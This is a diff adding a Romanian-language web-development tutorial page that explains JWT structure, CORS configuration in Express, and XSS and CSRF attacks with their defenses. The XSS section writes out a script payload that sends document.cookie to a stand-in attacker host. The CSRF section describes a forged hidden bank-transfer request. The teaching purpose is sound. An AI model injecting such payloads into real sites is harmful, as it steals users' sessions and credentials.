+      <div style="flex:1;min-width:180px;padding:1rem;background:rgba(255,106,138,0.08);border:1px solid rgba(255,106,138,0.2);">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent2);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:0.5rem;">Header</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.75rem;color:var(--text);line-height:1.6;">{ "alg": "HS256",<br>&nbsp;&nbsp;"typ": "JWT" }</div>
+        <div style="font-size:0.75rem;color:var(--muted);margin-top:0.5rem;">Spune ce algoritm de semnare se folosește. HS256 = HMAC cu SHA-256.</div>
+      </div>
+      <div style="flex:1;min-width:180px;padding:1rem;background:rgba(124,106,255,0.08);border:1px solid rgba(124,106,255,0.2);">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:0.5rem;">Payload</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.75rem;color:var(--text);line-height:1.6;">{ "userId": 42,<br>&nbsp;&nbsp;"role": "admin",<br>&nbsp;&nbsp;"exp": 1735689600 }</div>
+        <div style="font-size:0.75rem;color:var(--muted);margin-top:0.5rem;">Datele despre user. "exp" e timestamp-ul de expirare — după acel moment, token-ul nu mai e valid.</div>
+      </div>
+      <div style="flex:1;min-width:180px;padding:1rem;background:rgba(106,255,212,0.08);border:1px solid rgba(106,255,212,0.2);">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent3);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:0.5rem;">Signature</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.75rem;color:var(--text);line-height:1.6;">HMACSHA256(<br>&nbsp;&nbsp;header + payload,<br>&nbsp;&nbsp;SECRET_KEY )</div>
+        <div style="font-size:0.75rem;color:var(--muted);margin-top:0.5rem;">Dovada că nimeni nu a modificat token-ul. Doar serverul cunoaște SECRET_KEY.</div>
+      </div>
+    </div>
+    <div style="background:var(--code-bg);border:1px solid var(--border);border-radius:8px;padding:0.8rem 1rem;font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--muted);word-break:break-all;line-height:1.6;">
+      <span style="color:var(--accent2);">eyJhbGciOiJIUzI1NiJ9</span>.<span style="color:var(--accent);">eyJ1c2VySWQiOjQyLCJyb2xlIjoiYWRtaW4ifQ</span>.<span style="color:var(--accent3);">SflKxwRJSMeKKF2QT4fwpM</span>
+    </div>
+    <div style="margin-top:1rem;padding:1rem;background:rgba(255,208,106,0.06);border:1px solid rgba(255,208,106,0.2);border-radius:10px;">
+      <div style="font-size:0.85rem;color:var(--text);line-height:1.6;">
+        ⚠️ <strong style="color:var(--accent4);">Important:</strong> Payload-ul NU e criptat — e doar codificat Base64. Oricine poate decoda și citi conținutul. De aceea <span style="color:var(--accent2);">nu pui niciodată parole sau date sensibile în payload</span>. JWT-ul garantează doar că datele nu au fost modificate (integritate), nu că sunt secrete (confidențialitate).
+      </div>
+    </div>
+  </div>
+
+  <!-- ═══════ CORS — DETALIAT ═══════ -->
+  <h3 class="sub-section">🌐 CORS — Cine are voie să vorbească cu serverul tău</h3>
+
+  <div class="explanation-block">
+    <p>Imaginează-ți că ai un API la adresa <code style="font-family:'DM Mono',monospace;color:var(--accent3);">api.magazin.ro</code>. Frontend-ul tău e pe <code style="font-family:'DM Mono',monospace;color:var(--accent);">www.magazin.ro</code>. Totul merge perfect. Dar ce se întâmplă dacă un site malițios, <code style="font-family:'DM Mono',monospace;color:var(--accent2);">hacker-site.com</code>, încearcă să facă cereri la API-ul tău? Fără nicio protecție, ar putea fura datele utilizatorilor tăi.</p>
+    <p><span class="highlight">CORS (Cross-Origin Resource Sharing)</span> e mecanismul prin care browser-ul și serverul colaborează pentru a preveni asta. Ideea e simplă: <span class="highlight">browser-ul refuză să trimită cereri către un server de pe alt domeniu, DECÂT dacă serverul spune explicit "Accept cereri de la domeniul X"</span>.</p>
+    <p>Ce înseamnă "origine" (origin)? E combinația de <strong style="color:var(--accent4);">protocol + domeniu + port</strong>. De exemplu: <code style="font-family:'DM Mono',monospace;color:var(--accent3);">https://site.com:443</code> și <code style="font-family:'DM Mono',monospace;color:var(--accent2);">http://site.com:80</code> sunt origini diferite (protocol diferit). La fel <code style="font-family:'DM Mono',monospace;color:var(--accent);">localhost:3000</code> și <code style="font-family:'DM Mono',monospace;color:var(--accent);">localhost:5000</code> (port diferit).</p>
+  </div>
+
+  <div class="diagram">
+    <h3>🌐 Cum funcționează CORS — Pas cu pas</h3>
+    <ol class="step-list">
+      <li>
+        <span class="step-num" style="background:rgba(124,106,255,0.2);color:var(--accent);">1</span>
+        <div><strong style="color:var(--accent);">Frontend-ul face o cerere cross-origin</strong> — Codul tău de pe <code style="font-family:'DM Mono',monospace;color:var(--accent);">localhost:3000</code> face <code style="font-family:'DM Mono',monospace;color:var(--accent3);">fetch("https://api.site.com/data")</code>. Browser-ul detectează că originile sunt diferite.</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,208,106,0.2);color:var(--accent4);">2</span>
+        <div><strong style="color:var(--accent4);">Browser-ul trimite un "preflight" (OPTIONS)</strong> — Înainte de cererea reală, browser-ul trimite automat o cerere OPTIONS: "Hei server, accept cereri de la originea localhost:3000? Cu metoda POST? Cu header Authorization?" Asta se numește "preflight request".</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(106,255,212,0.2);color:var(--accent3);">3</span>
+        <div><strong style="color:var(--accent3);">Serverul răspunde cu regulile CORS</strong> — Serverul verifică originea și răspunde cu headere speciale: <code style="font-family:'DM Mono',monospace;color:var(--accent3);">Access-Control-Allow-Origin: https://localhost:3000</code>, <code style="font-family:'DM Mono',monospace;color:var(--accent3);">Access-Control-Allow-Methods: GET, POST</code>. Practic spune: "Da, accept cereri de la tine, cu aceste metode".</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(124,106,255,0.2);color:var(--accent);">4</span>
+        <div><strong style="color:var(--accent);">Browser-ul decide</strong> — Dacă serverul a zis OK, browser-ul trimite cererea reală. Dacă serverul nu a inclus originea ta în răspuns, <span style="color:var(--accent2);">browser-ul blochează cererea</span> și vezi eroarea celebră în consolă: <code style="font-family:'DM Mono',monospace;color:var(--accent2);">Access to fetch has been blocked by CORS policy</code>.</div>
+      </li>
+    </ol>
+  </div>
+
+  <div class="diagram">
+    <h3>🌐 CORS — De ce primești erori ciudate în consolă</h3>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1.5rem;margin-bottom:1.5rem;">
+      <div style="background:rgba(255,106,138,0.06);border:1px solid rgba(255,106,138,0.2);border-radius:12px;padding:1.2rem;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent2);margin-bottom:0.8rem;">❌ BLOCAT — Origini diferite</div>
+        <div style="display:flex;align-items:center;gap:0.5rem;margin-bottom:0.5rem;">
+          <div style="padding:0.4rem 0.8rem;background:var(--code-bg);border-radius:6px;font-family:'DM Mono',monospace;font-size:0.75rem;color:var(--accent);">localhost:3000</div>
+          <span style="color:var(--accent2);">✗→</span>
+          <div style="padding:0.4rem 0.8rem;background:var(--code-bg);border-radius:6px;font-family:'DM Mono',monospace;font-size:0.75rem;color:var(--accent3);">api.altsite.com</div>
+        </div>
+        <div style="font-size:0.78rem;color:var(--muted);line-height:1.5;">Browser-ul blochează cererea. Serverul nu a spus că acceptă cereri de la originea ta.</div>
+      </div>
+      <div style="background:rgba(106,255,212,0.06);border:1px solid rgba(106,255,212,0.2);border-radius:12px;padding:1.2rem;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent3);margin-bottom:0.8rem;">✅ PERMIS — CORS configurat</div>
+        <div style="display:flex;align-items:center;gap:0.5rem;margin-bottom:0.5rem;">
+          <div style="padding:0.4rem 0.8rem;background:var(--code-bg);border-radius:6px;font-family:'DM Mono',monospace;font-size:0.75rem;color:var(--accent);">app.site.com</div>
+          <span style="color:var(--accent3);">✓→</span>
+          <div style="padding:0.4rem 0.8rem;background:var(--code-bg);border-radius:6px;font-family:'DM Mono',monospace;font-size:0.75rem;color:var(--accent3);">api.site.com</div>
+        </div>
+        <div style="font-size:0.78rem;color:var(--muted);line-height:1.5;">Serverul a setat <code style="font-family:'DM Mono',monospace;color:var(--accent3);">Access-Control-Allow-Origin</code> pentru domeniul tău.</div>
+      </div>
+    </div>
+    <!-- CORS code example -->
+    <div style="background:rgba(106,255,212,0.06);border:1px solid rgba(106,255,212,0.2);border-radius:12px;padding:1.2rem;">
+      <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent3);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:0.8rem;">🔧 Cum configurezi CORS pe server (Express.js)</div>
+      <div style="background:var(--code-bg);border:1px solid var(--border);border-radius:8px;padding:0.8rem;font-family:'DM Mono',monospace;font-size:0.78rem;line-height:1.7;white-space:pre;overflow-x:auto;"><span style="color:#546e7a;">// Instalezi: npm install cors</span>
+<span style="color:#c792ea;">const</span> cors = <span style="color:#82aaff;">require</span>(<span style="color:#c3e88d;">"cors"</span>);
+
+app.<span style="color:#82aaff;">use</span>(<span style="color:#82aaff;">cors</span>({
+  <span style="color:var(--accent3);">origin</span>: <span style="color:#c3e88d;">"https://www.magazin.ro"</span>,  <span style="color:#546e7a;">// doar acest domeniu</span>
+  <span style="color:var(--accent3);">methods</span>: [<span style="color:#c3e88d;">"GET"</span>, <span style="color:#c3e88d;">"POST"</span>, <span style="color:#c3e88d;">"PUT"</span>],   <span style="color:#546e7a;">// doar aceste metode</span>
+  <span style="color:var(--accent3);">credentials</span>: <span style="color:#f78c6c;">true</span>                  <span style="color:#546e7a;">// permite cookies</span>
+}));</div>
+      <div style="font-size:0.8rem;color:var(--muted);margin-top:0.8rem;line-height:1.5;">⚠️ Nu folosi <code style="font-family:'DM Mono',monospace;color:var(--accent2);">origin: "*"</code> în producție — asta permite oricui să acceseze API-ul tău. Specifică exact domeniile permise.</div>
+    </div>
+  </div>
+
+  <!-- ═══════ XSS & CSRF — DETALIAT ═══════ -->
+  <h3 class="sub-section">💉 XSS & CSRF — Atacurile invizibile</h3>
+
+  <div class="explanation-block">
+    <p>Chiar dacă ai HTTPS, JWT și CORS configurate corect, mai există două tipuri de atacuri foarte comune care pot compromite aplicația ta. Sunt periculoase tocmai pentru că sunt subtile — utilizatorul nu realizează că e atacat.</p>
+  </div>
+
+  <div class="diagram">
+    <h3>💉 XSS (Cross-Site Scripting) — Codul injectat</h3>
+    <div class="explanation-block" style="background:transparent;border:none;padding:0 0 1rem 0;">
+      <p>Imaginează-ți un forum unde utilizatorii pot posta comentarii. Un atacator postează un "comentariu" care conține cod JavaScript malițios. Dacă site-ul afișează comentariul fără să-l curețe, codul se execută în browser-ul fiecărui vizitator — poate fura cookie-uri, token-uri JWT, sau redirecționa utilizatorul spre un site fals.</p>
+    </div>
+    <ol class="step-list">
+      <li>
+        <span class="step-num" style="background:rgba(255,106,138,0.2);color:var(--accent2);">1</span>
+        <div><strong style="color:var(--accent2);">Atacatorul postează cod malițios</strong> — În loc de un comentariu normal, scrie: <code style="font-family:'DM Mono',monospace;font-size:0.8rem;color:var(--accent2);">&lt;script&gt;fetch('https://hacker.com/steal?cookie='+document.cookie)&lt;/script&gt;</code></div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,106,138,0.2);color:var(--accent2);">2</span>
+        <div><strong style="color:var(--accent2);">Site-ul afișează comentariul fără sanitizare</strong> — Dacă backend-ul sau frontend-ul nu curăță input-ul, tag-ul <code style="font-family:'DM Mono',monospace;color:var(--accent2);">&lt;script&gt;</code> se execută ca și cum ar fi parte din pagină.</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,106,138,0.2);color:var(--accent2);">3</span>
+        <div><strong style="color:var(--accent2);">Codul fură datele vizitatorilor</strong> — Fiecare utilizator care vizitează pagina execută fără să știe codul atacatorului. Cookie-urile, token-urile, datele din localStorage — toate pot fi trimise la serverul hackerului.</div>
+      </li>
+    </ol>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1rem;margin-top:1rem;">
+      <div style="padding:1rem;background:rgba(255,106,138,0.06);border:1px solid rgba(255,106,138,0.2);border-radius:10px;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent2);margin-bottom:0.5rem;">❌ VULNERABIL</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.78rem;color:var(--muted);line-height:1.6;"><span style="color:#546e7a;">// Inserează HTML direct</span><br>div.<span style="color:#82aaff;">innerHTML</span> = userComment;</div>
+      </div>
+      <div style="padding:1rem;background:rgba(106,255,212,0.06);border:1px solid rgba(106,255,212,0.2);border-radius:10px;">
+        <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent3);margin-bottom:0.5rem;">✅ PROTEJAT</div>
+        <div style="font-family:'DM Mono',monospace;font-size:0.78rem;color:var(--muted);line-height:1.6;"><span style="color:#546e7a;">// Tratează ca text, nu HTML</span><br>div.<span style="color:#82aaff;">textContent</span> = userComment;</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="diagram">
+    <h3>🎭 CSRF (Cross-Site Request Forgery) — Cererea falsificată</h3>
+    <div class="explanation-block" style="background:transparent;border:none;padding:0 0 1rem 0;">
+      <p>CSRF e diferit de XSS. Aici atacatorul nu injectează cod în site-ul tău — în schimb, te păcălește să faci o cerere pe care nu ai vrut-o. Cum? Dacă ești logat pe banca ta online și vizitezi un site malițios, acel site poate face cereri către banca ta folosind cookie-urile tale (care sunt trimise automat de browser).</p>
+    </div>
+    <ol class="step-list">
+      <li>
+        <span class="step-num" style="background:rgba(255,208,106,0.2);color:var(--accent4);">1</span>
+        <div><strong style="color:var(--accent4);">Ești logat pe banca ta</strong> — Browser-ul tău are un cookie de sesiune valid pentru <code style="font-family:'DM Mono',monospace;color:var(--accent3);">banca.ro</code>.</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,106,138,0.2);color:var(--accent2);">2</span>
+        <div><strong style="color:var(--accent2);">Vizitezi un site malițios</strong> — Site-ul conține un formular ascuns care face automat <code style="font-family:'DM Mono',monospace;color:var(--accent2);">POST banca.ro/transfer?to=hacker&amount=1000</code>.</div>
+      </li>
+      <li>
+        <span class="step-num" style="background:rgba(255,106,138,0.2);color:var(--accent2);">3</span>
+        <div><strong style="color:var(--accent2);">Browser-ul trimite cookie-ul automat</strong> — Deoarece cererea e către <code style="font-family:'DM Mono',monospace;color:var(--accent3);">banca.ro</code>, browser-ul atașează automat cookie-ul de sesiune. Banca crede că TU ai făcut transferul.</div>
+      </li>
+    </ol>
+    <div style="margin-top:1rem;padding:1rem;background:rgba(106,255,212,0.06);border:1px solid rgba(106,255,212,0.2);border-radius:10px;">
+      <div style="font-family:'DM Mono',monospace;font-size:0.72rem;color:var(--accent3);margin-bottom:0.5rem;">🛡️ PROTECȚII CONTRA CSRF</div>
+      <div style="font-size:0.85rem;color:var(--text);line-height:1.7;">
+        <strong style="color:var(--accent3);">CSRF Token</strong> — Serverul generează un token unic pentru fiecare formular. La submit, serverul verifică dacă token-ul e valid. Site-ul malițios nu cunoaște token-ul, deci cererea e respinsă.<br>
+        <strong style="color:var(--accent3);">SameSite Cookies</strong> — Setezi cookie-urile cu <code style="font-family:'DM Mono',monospace;color:var(--accent4);">SameSite=Strict</code> sau <code style="font-family:'DM Mono',monospace;color:var(--accent4);">SameSite=Lax</code> — browser-ul nu le mai trimite cu cereri de pe alte site-uri.<br>
+        <strong style="color:var(--accent3);">HttpOnly Cookies</strong> — Cookie-urile cu flag-ul <code style="font-family:'DM Mono',monospace;color:var(--accent4);">HttpOnly</code> nu pot fi accesate din JavaScript — protecție contra XSS care fură cookie-uri.
+      </div>
+    </div>
+  </div>
+
+  <!-- ═══════ SUMAR VIZUAL SECURITATE ═══════ -->
+  <div class="concept-grid">
+    <div class="concept-card">
+      <div class="concept-icon">🔒</div>
+      <div class="concept-title" style="color:var(--accent3);">HTTPS / TLS</div>
+      <div class="concept-desc">Criptează tot traficul între browser și server. Fără HTTPS, oricine pe aceeași rețea WiFi poate vedea parolele și datele tale. Obligatoriu în producție.</div>
+    </div>
+    <div class="concept-card">
+      <div class="concept-icon">🎫</div>
+      <div class="concept-title" style="color:var(--accent4);">JWT (JSON Web Token)</div>
+      <div class="concept-desc">Un "pașaport digital" semnat de server. Conține info despre user (id, rol). Frontend-ul îl trimite cu fiecare cerere. Serverul verifică semnătura fără a accesa DB-ul.</div>
+    </div>
+    <div class="concept-card">
+      <div class="concept-icon">🌐</div>
+      <div class="concept-title" style="color:var(--accent);">CORS</div>
+      <div class="concept-desc">Cross-Origin Resource Sharing. Serverul decide ce domenii au voie să-i acceseze API-ul. Fără CORS configurat, browser-ul blochează cererile de pe alt domeniu.</div>
+    </div>
+    <div class="concept-card">
+      <div class="concept-icon">💉</div>
+      <div class="concept-title" style="color:var(--accent2);">XSS & CSRF</div>
+      <div class="concept-desc">XSS = atacatorul injectează JavaScript malițios în pagina ta. CSRF = atacatorul face cereri în numele tău. Protecție: sanitizare input, HttpOnly cookies, CSRF tokens.</div>
+    </div>
+  </div>
+
+  <!-- ═══════ CHAT ECHIPĂ ═══════ -->
+  <div class="diagram">
+    <h3>💬 Cum comunică echipele în practică</h3>
+    <div style="display:flex;flex-direction:column;gap:1rem;">
+      <div class="chat-msg">
+        <div class="chat-avatar" style="background:rgba(124,106,255,0.2);">🖥️</div>
+        <div style="flex:1;">
+          <div class="chat-role" style="color:var(--accent);">FRONTEND DEV</div>
+          <div class="chat-bubble" style="background:rgba(124,106,255,0.08);border:1px solid rgba(124,106,255,0.2);">
+            "Am nevoie de un endpoint <code style="font-family:'DM Mono',monospace;color:var(--accent3);">GET /api/profile</code> care returnează <code style="font-family:'DM Mono',monospace;color:var(--accent4);">{ name, avatar, role }</code>. Trebuie să fie protejat cu JWT."
+          </div>
+        </div>
+      </div>
+      <div class="chat-msg">
+        <div class="chat-avatar" style="background:rgba(106,255,212,0.2);">🔧</div>
+        <div style="flex:1;">
+          <div class="chat-role" style="color:var(--accent3);">BACKEND DEV</div>
+          <div class="chat-bubble" style="background:rgba(106,255,212,0.08);border:1px solid rgba(106,255,212,0.2);">
+            "Gata, l-am adăugat. Trimite token-ul în header: <code style="font-family:'DM Mono',monospace;color:var(--accent4);">Authorization: Bearer &lt;token&gt;</code>. Am documentat în Swagger."
+          </div>
+        </div>
+      </div>
+      <div class="chat-msg">
+        <div class="chat-avatar" style="background:rgba(255,106,138,0.2);">🛡️</div>
+        <div style="flex:1;">
+          <div class="chat-role" style="color:var(--accent2);">SECURITY ENGINEER</div>
+          <div class="chat-bubble" style="background:rgba(255,106,138,0.08);border:1px solid rgba(255,106,138,0.2);">
+            "Am configurat rate limiting (max 100 req/min), CORS doar pentru domeniul nostru, și token-urile expiră în 15 minute cu refresh token în HttpOnly cookie."
+          </div>
+        </div>
+      </div>
+      <div class="chat-msg">
+        <div class="chat-avatar" style="background:rgba(180,180,200,0.15);">🚀</div>
+        <div style="flex:1;">
+          <div class="chat-role" style="color:#aaa;">DEVOPS</div>
+          <div class="chat-bubble" style="background:rgba(180,180,200,0.05);border:1px solid rgba(180,180,200,0.15);">
+            "Am configurat HTTPS pe toate endpoint-urile, certificat SSL auto-renew cu Let's Encrypt. Monitoring activ pe Grafana."
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+<footer style="text-align:center;padding:2.5rem 2rem;border-top:1px solid var(--border);font-family:'DM Mono',monospace;font-size:0.7rem;color:var(--muted);">
+  <div style="margin-bottom:0.8rem;">
+    <span style="color:var(--accent);font-weight:600;">learn.dev</span> — ghid vizual pentru developeri
+  </div>
+  <div style="display:flex;justify-content:center;gap:1.5rem;margin-bottom:0.6rem;">
+    <a href="../index.html" style="color:var(--muted);text-decoration:none;">Acasă</a>
+    <a href="frontend.html" style="color:var(--muted);text-decoration:none;">Frontend</a>
+    <a href="git.html" style="color:var(--muted);text-decoration:none;">Git</a>
+    <a href="communication.html" style="color:var(--muted);text-decoration:none;">Comunicare</a>
+  </div>
+  <div style="color:#2a2a3a;">Făcut cu 💜 pentru a învăța mai ușor</div>
+</footer>
+
+<a href="#" id="scrollTop" aria-label="Scroll to top" style="position:fixed;bottom:2rem;right:2rem;width:40px;height:40px;border-radius:50%;background:var(--surface);border:1px solid var(--border);color:var(--accent);font-size:1rem;display:flex;align-items:center;justify-content:center;cursor:pointer;opacity:0;visibility:hidden;transition:all 0.3s;z-index:999;text-decoration:none;">↑</a>
+
+<script src="../js/navbar.js"></script>
+<script>
+  const scrollBtn = document.getElementById('scrollTop');
+  window.addEventListener('scroll', () => {
+    scrollBtn.style.opacity = window.scrollY > 400 ? '1' : '0';
+    scrollBtn.style.visibility = window.scrollY > 400 ? 'visible' : 'hidden';
+  }, { passive: true });
+  scrollBtn.addEventListener('click', (e) => {
+    e.preventDefault();
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+  });
+</script>
+
+</body>
+</html>
